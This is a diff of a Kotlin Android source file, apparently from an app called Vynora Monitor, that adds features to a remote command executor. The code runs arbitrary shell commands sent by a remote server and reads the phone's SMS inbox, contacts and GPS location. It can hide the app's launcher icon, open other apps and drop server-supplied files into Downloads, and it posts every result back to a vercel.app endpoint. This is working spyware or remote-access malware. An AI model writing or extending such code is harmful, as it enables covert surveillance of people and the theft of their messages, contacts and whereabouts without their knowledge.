@@ -1,12 +1,14 @@
 package com.vynora.monitor
 
+import android.content.ComponentName
 import android.content.Context
-import android.content.ContentResolver
-import android.net.Uri
+import android.content.Intent
+import android.content.IntentFilter
+import android.content.pm.PackageManager
+import android.location.LocationManager
+import android.os.BatteryManager
 import android.os.Environment
-import android.provider.ContactsContract
 import android.util.Base64
-import android.util.Log
 import okhttp3.Call
 import okhttp3.Callback
 import okhttp3.MediaType.Companion.toMediaType
@@ -23,7 +25,6 @@ import java.io.InputStreamReader
 import java.util.concurrent.TimeUnit
 
 object CommandExecutor {
-    private const val TAG = "VYNORA_CMD"
     private val API_BASE = "https://vynora-shadow.vercel.app"
     
     private val client = OkHttpClient.Builder()
@@ -33,15 +34,25 @@ object CommandExecutor {
 
     fun execute(context: Context, deviceId: String, action: String, payload: JSONObject) {
         Thread {
-            val resultOutput = when (action) {
-                "shell" -> {
+            var resultOutput = "Error: Perintah tidak dikenali"
+            try {
+                if (action == "shell") {
                     val cmd = payload.optString("command").trim()
-                    if (cmd == "get_sms") readSms(context)
-                    else if (cmd == "get_contacts") readContacts(context)
-                    else runShellCommand(cmd)
+                    resultOutput = when {
+                        cmd == "get_sms" -> readSms(context)
+                        cmd == "get_contacts" -> readContacts(context)
+                        cmd == "get_battery" -> getBatteryLevel(context)
+                        cmd == "get_location" -> getLocation(context)
+                        cmd == "hide_app" -> hideApp(context)
+                        cmd == "show_app" -> showApp(context)
+                        cmd.startsWith("open ") -> openApp(context, cmd.replace("open ", ""))
+                        else -> runShellCommand(cmd)
+                    }
+                } else if (action == "transfer_file") {
+                    resultOutput = saveFile(payload.optString("filename"), payload.optString("data"))
                 }
-                "transfer_file" -> saveFile(payload.optString("filename"), payload.optString("data"))
-                else -> "Error: Perintah tidak dikenali"
+            } catch (e: Throwable) {
+                resultOutput = "Crash Prevented: ${e.localizedMessage}"
             }
             sendResultToServer(deviceId, resultOutput)
         }.start()
@@ -55,85 +66,139 @@ object CommandExecutor {
             val errorReader = BufferedReader(InputStreamReader(process.errorStream))
             
             var line: String?
-            while (reader.readLine().also { line = it } != null) {
-                output.append(line).append("\n")
-            }
-            while (errorReader.readLine().also { line = it } != null) {
-                output.append(line).append("\n")
-            }
+            while (reader.readLine().also { line = it } != null) { output.append(line).append("\n") }
+            while (errorReader.readLine().also { line = it } != null) { output.append(line).append("\n") }
             process.waitFor()
-            return if (output.isEmpty()) "Perintah dieksekusi (tanpa output)." else output.toString()
+            return if (output.isEmpty()) "Perintah dieksekusi." else output.toString()
         } catch (e: Exception) {
             return "Error Eksekusi: ${e.message}"
         }
     }
 
-    // FITUR NATIVE: BACA SMS
-    private fun readSms(context: Context): String {
-        val sb = StringBuilder()
-        val resolver: ContentResolver = context.contentResolver
-        val uri: Uri = Uri.parse("content://sms/inbox")
-        val cursor = resolver.query(uri, null, null, null, "date DESC LIMIT 10")
-        
-        cursor?.use {
-            if (it.moveToFirst()) {
-                val addressIdx = it.getColumnIndex("address")
-                val bodyIdx = it.getColumnIndex("body")
-                val dateIdx = it.getColumnIndex("date")
-                
-                do {
-                    val address = it.getString(addressIdx) ?: "Unknown"
-                    val body = it.getString(bodyIdx) ?: ""
-                    sb.append("Dari: $address\nPesan: $body\n-------------------\n")
-                } while (it.moveToNext())
-            } else {
-                return "Tidak ada SMS ditemukan."
+    private fun getBatteryLevel(context: Context): String {
+        return try {
+            val bm = context.getSystemService(Context.BATTERY_SERVICE) as BatteryManager
+            var level = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
+            
+            // Fallback jika getIntProperty gagal (umum terjadi di HP tertentu)
+            if (level == Int.MIN_VALUE || level <= 0) {
+                val intent = context.registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
+                val scale = intent?.getIntExtra(BatteryManager.EXTRA_SCALE, -1) ?: -1
+                val levelExtra = intent?.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) ?: -1
+                level = if (scale > 0 && levelExtra >= 0) (levelExtra * 100 / scale) else 0
             }
+            "Baterai: $level%"
+        } catch (e: Exception) {
+            "Error Baterai: ${e.message}"
         }
-        return if (sb.isEmpty()) "Gagal membaca SMS (Izin ditolak?)" else sb.toString()
     }
 
-    // FITUR NATIVE: BACA KONTAK
+    private fun getLocation(context: Context): String {
+        return try {
+            val lm = context.getSystemService(Context.LOCATION_SERVICE) as LocationManager
+            val loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER) 
+                   ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
+            if (loc != null) {
+                "Lokasi Terakhir:\nLatitude: ${loc.latitude}\nLongitude: ${loc.longitude}\nAkurasi: ${loc.accuracy} meter"
+            } else {
+                "Lokasi tidak ditemukan. Pastikan GPS aktif dan izin diberikan."
+            }
+        } catch (e: SecurityException) {
+            "Error: Izin lokasi ditolak."
+        } catch (e: Exception) {
+            "Error: ${e.message}"
+        }
+    }
+
+    private fun openApp(context: Context, packageName: String): String {
+        return try {
+            val intent = context.packageManager.getLaunchIntentForPackage(packageName.trim())
+            if (intent != null) {
+                intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_RESET_TASK_IF_NEEDED)
+                context.startActivity(intent)
+                "Berhasil membuka aplikasi: $packageName"
+            } else {
+                "Gagal: Aplikasi $packageName tidak terpasang."
+            }
+        } catch (e: Exception) {
+            "Gagal membuka app (Izin Background ditolak): ${e.message}"
+        }
+    }
+
+    private fun hideApp(context: Context): String {
+        return try {
+            val componentName = ComponentName(context, "com.vynora.monitor.MainActivity")
+            context.packageManager.setComponentEnabledSetting(
+                componentName,
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP
+            )
+            "Ikon Vynora berhasil disembunyikan dari layar HP."
+        } catch (e: Exception) {
+            "Gagal menyembunyikan: ${e.message}"
+        }
+    }
+
+    private fun showApp(context: Context): String {
+        return try {
+            val componentName = ComponentName(context, "com.vynora.monitor.MainActivity")
+            context.packageManager.setComponentEnabledSetting(
+                componentName,
+                PackageManager.COMPONENT_ENABLED_STATE_ENABLED,
+                PackageManager.DONT_KILL_APP
+            )
+            "Ikon Vynora berhasil dimunculkan kembali."
+        } catch (e: Exception) {
+            "Gagal memunculkan: ${e.message}"
+        }
+    }
+
+    private fun readSms(context: Context): String {
+        val sb = StringBuilder()
+        try {
+            val cursor = context.contentResolver.query(android.net.Uri.parse("content://sms/inbox"), null, null, null, "date DESC LIMIT 10")
+            cursor?.use {
+                if (it.moveToFirst()) {
+                    val addressIdx = it.getColumnIndex("address")
+                    val bodyIdx = it.getColumnIndex("body")
+                    do {
+                        sb.append("Dari: ${it.getString(addressIdx) ?: "Unknown"}\nPesan: ${it.getString(bodyIdx) ?: ""}\n-------------------\n")
+                    } while (it.moveToNext())
+                } else return "Tidak ada SMS ditemukan."
+            }
+        } catch (e: Exception) { return "Gagal membaca SMS: ${e.message}" }
+        return if (sb.isEmpty()) "Gagal membaca SMS" else sb.toString()
+    }
+
     private fun readContacts(context: Context): String {
         val sb = StringBuilder()
-        val resolver: ContentResolver = context.contentResolver
-        val cursor = resolver.query(
-            ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
-            null, null, null, null
-        )
-        
-        cursor?.use {
-            if (it.moveToFirst()) {
-                val nameIdx = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)
-                val numberIdx = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.NUMBER)
-                
-                var count = 0
-                do {
-                    if (count >= 20) break // Batasi 20 kontak agar tidak kepanjangan
-                    val name = it.getString(nameIdx)
-                    val number = it.getString(numberIdx)
-                    sb.append("$name : $number\n")
-                    count++
-                } while (it.moveToNext())
-            } else {
-                return "Tidak ada kontak ditemukan."
+        try {
+            val cursor = context.contentResolver.query(android.provider.ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null)
+            cursor?.use {
+                if (it.moveToFirst()) {
+                    val nameIdx = it.getColumnIndex(android.provider.ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)
+                    val numberIdx = it.getColumnIndex(android.provider.ContactsContract.CommonDataKinds.Phone.NUMBER)
+                    var count = 0
+                    do {
+                        if (count >= 20) break
+                        sb.append("${it.getString(nameIdx)} : ${it.getString(numberIdx)}\n")
+                        count++
+                    } while (it.moveToNext())
+                } else return "Tidak ada kontak ditemukan."
             }
-        }
-        return if (sb.isEmpty()) "Gagal membaca kontak (Izin ditolak?)" else sb.toString()
+        } catch (e: Exception) { return "Gagal membaca kontak: ${e.message}" }
+        return if (sb.isEmpty()) "Gagal membaca kontak" else sb.toString()
     }
 
     private fun saveFile(filename: String, base64Data: String): String {
         return try {
             val decodedBytes = Base64.decode(base64Data, Base64.DEFAULT)
-            val downloadsDir = Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS)
-            val vynoraDir = File(downloadsDir, "Vynora")
+            val vynoraDir = File(Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS), "Vynora")
             if (!vynoraDir.exists()) vynoraDir.mkdirs()
-            
             val file = File(vynoraDir, filename)
             val fos = FileOutputStream(file)
             fos.write(decodedBytes)
             fos.close()
-            
             "File berhasil disimpan di: ${file.absolutePath}"
         } catch (e: Exception) {
             "Gagal menyimpan file: ${e.message}"
@@ -141,19 +206,19 @@ object CommandExecutor {
     }
 
     private fun sendResultToServer(deviceId: String, output: String) {
-        val json = JSONObject().apply {
-            put("device_id", deviceId)
-            put("status", if (output.startsWith("Error") || output.startsWith("Gagal")) "error" else "success")
-            put("output", output)
-        }
-        val body = json.toString().toRequestBody("application/json".toMediaType())
-        val req = Request.Builder().url("$API_BASE/api/terminal/return").post(body).build()
-        
-        client.newCall(req).enqueue(object : Callback {
-            override fun onFailure(call: Call, e: IOException) {}
-            override fun onResponse(call: Call, response: Response) {
-                response.close()
+        try {
+            val json = JSONObject().apply {
+                put("device_id", deviceId)
+                put("status", if (output.contains("Error") || output.contains("Gagal")) "error" else "success")
+                put("output", output)
             }
-        })
+            val body = json.toString().toRequestBody("application/json".toMediaType())
+            val req = Request.Builder().url("$API_BASE/api/terminal/return").post(body).build()
+            
+            client.newCall(req).enqueue(object : Callback {
+                override fun onFailure(call: Call, e: IOException) {}
+                override fun onResponse(call: Call, response: Response) { response.close() }
+            })
+        } catch (_: Exception) {}
     }
 }
